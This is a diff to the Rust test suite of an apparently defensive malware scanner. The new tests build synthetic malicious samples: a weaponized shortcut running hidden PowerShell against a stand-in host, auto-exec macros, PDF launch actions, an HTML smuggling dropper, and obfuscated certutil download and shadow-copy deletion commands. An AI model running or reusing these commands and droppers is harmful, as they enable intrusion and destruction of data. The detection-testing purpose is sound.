@@ -874,7 +874,7 @@ fn dashboard_serves_ui_enforces_csrf_and_scans_via_api() {
     // 2. GET /api/status returns valid JSON counters.
     let st = send_http("GET /api/status HTTP/1.1\r\nHost: localhost\r\nConnection: close\r\n\r\n");
     assert!(st.starts_with("HTTP/1.1 200 OK"));
-    assert!(st.contains("\"version\":\"1.1.0\""));
+    assert!(st.contains("\"version\":\"1.2.0\""));
 
     // 3. POST /api/scan without CSRF token MUST be rejected (403).
     let body = sample.to_string_lossy();
@@ -1116,4 +1116,280 @@ fn network_auditor_flags_c2_lolbin_dropzone_and_snapshots_live_tcp() {
         let live = snapshot_tcp_connections().expect("GetExtendedTcpTable should succeed");
         assert!(!live.is_empty(), "expected active TCP rows on running Windows host");
     }
+}
+
+#[test]
+fn document_lnk_pdf_and_html_smuggling_scanners_detect_threats() {
+    use std::io::Write;
+    let engine = ScanEngine::new();
+    let cfg = ScanConfig::default();
+
+    // 1. Synthetic weaponized binary .lnk (MS-SHLLINK) invoking powershell with hidden window + padding.
+    let mut lnk = vec![0u8; 76];
+    lnk[0..4].copy_from_slice(&[0x4C, 0x00, 0x00, 0x00]);
+    lnk[4..20].copy_from_slice(&[
+        0x01, 0x14, 0x02, 0x00, 0x00, 0x00, 0x00, 0x00, 0xC0, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+        0x46,
+    ]);
+    // Flags: HasRelativePath (0x08) | HasArguments (0x20) | IsUnicode (0x80) = 0xA8.
+    lnk[20..24].copy_from_slice(&0x0000_00A8u32.to_le_bytes());
+    // ShowCommand = SW_SHOWMINNOACTIVE (7).
+    lnk[60..64].copy_from_slice(&7u32.to_le_bytes());
+    let push_u16_str = |buf: &mut Vec<u8>, s: &str| {
+        let u16s: Vec<u16> = s.encode_utf16().collect();
+        buf.extend_from_slice(&(u16s.len() as u16).to_le_bytes());
+        for w in u16s {
+            buf.extend_from_slice(&w.to_le_bytes());
+        }
+    };
+    push_u16_str(&mut lnk, r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe");
+    let padded = format!("{}-nop -w hidden https://example.invalid/stage.ps1", " ".repeat(90));
+    push_u16_str(&mut lnk, &padded);
+
+    let v_lnk = engine.scan_bytes(Path::new("invoice.pdf.lnk"), &lnk, &cfg);
+    assert_eq!(v_lnk.file_kind, rubber::FileKind::Lnk);
+    assert_eq!(v_lnk.severity, Severity::Malicious);
+    assert!(v_lnk.findings.iter().any(|f| f.rule_id == "LNK.WEAPONIZED_SHORTCUT"));
+
+    // 2. Synthetic OOXML .docm with auto-exec VBA macro + external remote template injection.
+    let mut ooxml_buf = std::io::Cursor::new(Vec::new());
+    {
+        let mut zw = zip::ZipWriter::new(&mut ooxml_buf);
+        let opts = zip::write::SimpleFileOptions::default();
+        zw.start_file("[Content_Types].xml", opts).unwrap();
+        zw.write_all(b"<Types></Types>").unwrap();
+        zw.start_file("word/vbaProject.bin", opts).unwrap();
+        zw.write_all(b"Sub AutoOpen()\r\nCreateObject(\"WScript.Shell\").Run \"powershell\"\r\nEnd Sub").unwrap();
+        zw.start_file("word/_rels/settings.xml.rels", opts).unwrap();
+        zw.write_all(b"<Relationship Type=\"attachedTemplate\" Target=\"https://example.invalid/tpl.dotm\" TargetMode=\"External\"/>").unwrap();
+        zw.finish().unwrap();
+    }
+    let v_doc = engine.scan_bytes(Path::new("report.docm"), &ooxml_buf.into_inner(), &cfg);
+    assert_eq!(v_doc.file_kind, rubber::FileKind::Document);
+    assert_eq!(v_doc.severity, Severity::Malicious);
+    assert!(v_doc.findings.iter().any(|f| f.rule_id == "DOC.VBA_AUTOEXEC_MACRO"));
+    assert!(v_doc.findings.iter().any(|f| f.rule_id == "DOC.REMOTE_TEMPLATE_INJECTION"));
+
+    // 3. Synthetic PDF combining /JavaScript + /OpenAction + /Launch.
+    let pdf = b"%PDF-1.7\n1 0 obj << /OpenAction << /S /JavaScript /JS (app.alert(1)) >> /Launch (cmd.exe) >> endobj\n%%EOF";
+    let v_pdf = engine.scan_bytes(Path::new("statement.pdf"), pdf, &cfg);
+    assert_eq!(v_pdf.file_kind, rubber::FileKind::Pdf);
+    assert_eq!(v_pdf.severity, Severity::Malicious);
+    assert!(v_pdf.findings.iter().any(|f| f.rule_id == "PDF.LAUNCH_ACTION"));
+    assert!(v_pdf.findings.iter().any(|f| f.rule_id == "PDF.AUTO_JAVASCRIPT"));
+
+    // 4. Synthetic HTML smuggling dropper.
+    let html = b"<html><script>const b=atob('TVqQAAMAAAA=');const blob=new Blob([new Uint8Array(b.length)]);const a=document.createElement('a');a.href=URL.createObjectURL(blob);a.download='doc.iso';a.click();</script></html>";
+    let v_html = engine.scan_bytes(Path::new("viewer.html"), html, &cfg);
+    assert_eq!(v_html.file_kind, rubber::FileKind::Html);
+    assert_eq!(v_html.severity, Severity::Malicious);
+    assert!(v_html.findings.iter().any(|f| f.rule_id == "HTML.SMUGGLING_DROPPER"));
+}
+
+#[test]
+fn ntfs_motw_hidden_ads_and_source_fp_exemption() {
+    let base = std::env::temp_dir().join(format!("rubber_ntfs_v12_{}", std::process::id()));
+    let _ = fs::remove_dir_all(&base);
+    fs::create_dir_all(&base).unwrap();
+
+    let engine = ScanEngine::new();
+    let cfg = ScanConfig::default();
+
+    // 1. Rust source code containing defensive keyword strings must NOT trigger script heuristic FPs.
+    let rs_file = base.join("detector.rs");
+    fs::write(
+        &rs_file,
+        "const CHECK: &str = \"vssadmin delete shadows; Set-MpPreference -DisableRealtimeMonitoring; certutil -urlcache\";\n",
+    )
+    .unwrap();
+    let v_rs = engine.scan_file(&rs_file, &cfg).unwrap();
+    assert_eq!(v_rs.severity, Severity::Clean, "Rust source file must not false-flag: {:?}", v_rs.findings);
+
+    // 2. Mark-of-the-Web parser works deterministically.
+    let motw = rubber::parse_zone_identifier("[ZoneTransfer]\r\nZoneId=3\r\nHostUrl=https://downloads.example/app.ps1\r\n")
+        .expect("parse Zone.Identifier");
+    assert_eq!(motw.zone_id, 3);
+    assert_eq!(motw.host_url.as_deref(), Some("https://downloads.example/app.ps1"));
+
+    // 3. On live NTFS, attach a real :Zone.Identifier + a hidden ADS containing a synthetic PE / marker.
+    #[cfg(windows)]
+    {
+        let carrier = base.join("notes.txt");
+        fs::write(&carrier, b"completely benign visible text file").unwrap();
+        let marker = format!("{}{}", SYNTHETIC_TEST_MARKER_PARTS.0, SYNTHETIC_TEST_MARKER_PARTS.1);
+        let mut hidden_ads = carrier.as_os_str().to_os_string();
+        hidden_ads.push(":secret_payload.bin");
+        fs::write(&hidden_ads, marker.as_bytes()).unwrap();
+
+        let streams = rubber::enumerate_alternate_streams(&carrier);
+        assert!(
+            streams.iter().any(|s| s.to_ascii_lowercase().contains("secret_payload.bin")),
+            "expected hidden ADS in {streams:?}"
+        );
+
+        let v_ads = engine.scan_file(&carrier, &cfg).unwrap();
+        assert_eq!(v_ads.severity, Severity::Malicious);
+        assert!(v_ads.findings.iter().any(|f| f.rule_id == "NTFS.HIDDEN_ADS_PAYLOAD"));
+
+        // Attach :Zone.Identifier to a suspicious PowerShell script and verify MotW boost.
+        let dl_script = base.join("dl.ps1");
+        fs::write(&dl_script, b"certutil -urlcache -split -f https://example.invalid/a.bin").unwrap();
+        let mut zid = dl_script.as_os_str().to_os_string();
+        zid.push(":Zone.Identifier");
+        fs::write(&zid, "[ZoneTransfer]\r\nZoneId=3\r\nHostUrl=https://example.invalid/dl.ps1\r\n").unwrap();
+        let v_motw = engine.scan_file(&dl_script, &cfg).unwrap();
+        assert!(
+            v_motw.findings.iter().any(|f| f.rule_id == "TRUST.MOTW_INTERNET_ORIGIN"),
+            "expected MotW finding: {:?}",
+            v_motw.findings
+        );
+    }
+
+    let _ = fs::remove_dir_all(&base);
+}
+
+#[test]
+fn pe_imphash_overlay_and_offline_blocked_cert_rules() {
+    // 1. Build synthetic PE with imports and verify deterministic Mandiant imphash + rule match.
+    let mut pe = build_injection_pe64();
+    let mut tmp_findings = Vec::new();
+    let summary = rubber::pe::analyze_pe(Path::new("sample.exe"), &pe, &mut tmp_findings)
+        .expect("parse synthetic PE");
+    let ih = summary.imphash.expect("imphash should be computed");
+    assert_eq!(ih.len(), 32);
+
+    // Load an external imphash rule matching this exact synthetic PE.
+    let mut pack = rubber::LoadedRulePack::default();
+    rubber::parse_rules_text(
+        &format!("imphash {ih} 80 EXT.IMPHASH_FAMILY | Synthetic imphash family match\n"),
+        &mut pack,
+    )
+    .expect("parse imphash rule");
+    let eng = ScanEngine::with_rules(pack, None);
+    let v_ih = eng.scan_bytes(Path::new("sample.exe"), &pe, &ScanConfig::default());
+    assert!(v_ih.findings.iter().any(|f| f.rule_id == "EXT.IMPHASH_FAMILY"));
+
+    // 2. Append an embedded PE inside an overlay and verify PE.EMBEDDED_OVERLAY_PE triggers.
+    let inner_pe = build_clean_pe64();
+    pe.extend_from_slice(&inner_pe);
+    let mut ov_findings = Vec::new();
+    let _ = rubber::pe::analyze_pe(Path::new("dropper.exe"), &pe, &mut ov_findings);
+    assert!(
+        ov_findings.iter().any(|f| f.rule_id == "PE.EMBEDDED_OVERLAY_PE"),
+        "expected PE.EMBEDDED_OVERLAY_PE in {ov_findings:?}"
+    );
+
+    // 3. Offline blocked_cert rule parses cleanly and blocks a real signed Windows binary's cert thumbprint.
+    #[cfg(windows)]
+    {
+        let notepad = Path::new(r"C:\Windows\System32\notepad.exe");
+        if notepad.is_file() {
+            let certs = rubber::extract_embedded_cert_sha256s(notepad);
+            if let Some(first_cert) = certs.first() {
+                let mut block_pack = rubber::LoadedRulePack::default();
+                let cert_hex = hex_encode(first_cert);
+                rubber::parse_rules_text(
+                    &format!("blocked_cert {cert_hex} 85 EXT.REVOKED_CERT | Offline revoked test cert\n"),
+                    &mut block_pack,
+                )
+                .unwrap();
+                let block_eng = ScanEngine::with_rules(block_pack, None);
+                let v_blk = block_eng.scan_file(notepad, &ScanConfig::default()).unwrap();
+                assert_eq!(v_blk.trust, TrustStatus::Tampered);
+                assert!(v_blk.findings.iter().any(|f| f.rule_id == "EXT.REVOKED_CERT"));
+            }
+        }
+    }
+}
+
+#[test]
+fn v12_cmdline_deobf_tree_etw_dga_memscan_and_rule_staging() {
+    // 1. Cmdline caret & quote-splicing deobfuscation catches obfuscated certutil & shadow kill.
+    let obf_proc = ProcessInfo {
+        pid: 8801,
+        parent_pid: 4000,
+        exe_name: "cmd.exe".to_string(),
+        parent_name: Some("explorer.exe".to_string()),
+        image_path: None,
+        command_line: Some(r#"cmd /c c^e^r^t^u^t^i^l -u"r"l"c"a"c"h"e https://example.invalid/x.exe"#.to_string()),
+    };
+    let obf_alert = evaluate_process(&obf_proc).expect("obfuscated certutil must alert");
+    assert_eq!(obf_alert.severity, Severity::Malicious);
+    assert!(obf_alert.findings.iter().any(|f| f.rule_id == "BEH.CMDLINE_OBFUSCATION"));
+    assert!(obf_alert.findings.iter().any(|f| f.rule_id == "BEH.LOLBIN_CERTUTIL"));
+    assert!(obf_alert.findings.iter().any(|f| f.mitre.as_deref() == Some("T1105")));
+
+    // 2. ProcessTreeScorer accumulates multi-stage low-grade alerts across a lineage into >=70.
+    let mut tree = rubber::ProcessTreeScorer::new();
+    assert!(tree.record(500, 100, 0).is_none());
+    assert!(tree.record(501, 500, 40).is_none());
+    let esc = tree.record(502, 501, 35).expect("second stage in lineage should escalate");
+    assert_eq!(esc, (100, 75, 2));
+
+    // 3. Expanded driverless ETW event evaluators (WMI 5861, BITS 16403, .NET 151).
+    let wmi = rubber::evaluate_etw_event("wmi", 5861, 1234, "CommandLineEventConsumer powershell -enc ...")
+        .expect("WMI 5861 must alert");
+    assert_eq!(wmi.severity, Severity::Malicious);
+    assert!(wmi.findings.iter().any(|f| f.mitre.as_deref() == Some("T1546.003")));
+
+    let bits = rubber::evaluate_etw_event("bits", 16403, 1234, r"https://example.invalid/a.exe -> C:\Users\Public\a.exe")
+        .expect("BITS exec transfer must alert");
+    assert_eq!(bits.source, "etw_bits");
+
+    let dotnet = rubber::evaluate_etw_event("dotnet", 151, 1234, "Rubeus, Version=1.0.0.0")
+        .expect("offensive .NET assembly must alert");
+    assert_eq!(dotnet.severity, Severity::Malicious);
+
+    // 4. DNS DGA detector + external domain rule + live non-admin DNS cache query.
+    let dga = rubber::evaluate_domain("xqk8vzn3pbm7rft2w.com", &[]).expect("DGA domain must alert");
+    assert!(dga.findings.iter().any(|f| f.rule_id == "NET.DGA_DOMAIN"));
+    assert!(rubber::evaluate_domain("github.com", &[]).is_none());
+    let dom_rules = vec![rubber::ExternalDomainRule {
+        domain: "bad-c2.example".to_string(),
+        rule_id: "EXT.BAD_DOMAIN".to_string(),
+        score: 85,
+        detail: "Blocked C2 domain".to_string(),
+    }];
+    let dom_hit = rubber::evaluate_domain("sub.bad-c2.example", &dom_rules).expect("blocked subdomain must alert");
+    assert_eq!(dom_hit.severity, Severity::Malicious);
+    let _live_dns = rubber::snapshot_dns_cache();
+
+    // 5. User-mode memory scanner region evaluator detects unbacked PE in RWX private memory.
+    let synth_pe = build_clean_pe64();
+    let mut mem_findings = Vec::new();
+    rubber::evaluate_private_exec_region(
+        0x14000000,
+        "RWX",
+        &synth_pe,
+        &ScanEngine::new().signatures,
+        &mut mem_findings,
+    );
+    assert!(mem_findings.iter().any(|f| f.rule_id == "MEM.UNBACKED_PE_INJECTION"));
+
+    // Live self-process memory scan succeeds without Admin.
+    let self_report = rubber::scan_process_memory(
+        Some(std::process::id()),
+        true,
+        &ScanEngine::new().signatures,
+    )
+    .expect("live memscan on self PID should succeed");
+    assert_eq!(self_report.processes_scanned, 1);
+
+    // 6. Rule staging smoke-test catches dangerously short patterns (<6 bytes) and passes clean rules.
+    let base = std::env::temp_dir().join(format!("rubber_stage_test_{}", std::process::id()));
+    let _ = fs::remove_dir_all(&base);
+    fs::create_dir_all(&base).unwrap();
+    fs::write(base.join("bad.rules"), "pattern 80 TOO.SHORT abc | Overbroad\n").unwrap();
+    let bad_rep = rubber::test_rules_dir(&base, None).expect("staging run");
+    assert!(!bad_rep.passed, "short <6 byte pattern must fail staging test");
+
+    fs::write(
+        base.join("bad.rules"),
+        "pattern 80 GOOD.RULE SPECIFIC-UNIQUE-RULE-TOKEN | Clean specific rule\n",
+    )
+    .unwrap();
+    let good_rep = rubber::test_rules_dir(&base, None).expect("staging run");
+    assert!(good_rep.passed, "valid rule pack must pass staging test: {good_rep:?}");
+
+    let _ = fs::remove_dir_all(&base);
 }
